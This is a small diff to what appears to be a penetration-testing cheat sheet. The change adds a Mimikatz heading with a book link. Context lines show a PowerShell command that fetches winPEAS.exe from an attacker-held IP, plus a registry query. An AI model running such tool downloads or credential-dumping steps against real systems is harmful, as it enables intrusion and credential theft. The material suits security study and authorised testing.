@@ -152,6 +152,9 @@ powershell -c wget "http://10.4.3.98/winPEAS.exe" -outfile "winPEAS.exe"
 
 ***
 # Others
+### Mimikatz
+* https://www.oreilly.com/library/view/mastering-metasploit/9781788990615/4d7912bf-2a5e-4c45-abf4-0d11b38f5e45.xhtml
+
 ### Look up registry values
 `Reg Query "HKEY_LOCAL_MACHINE\Software\Microsoft\OLE\AppCompat" /s`
 
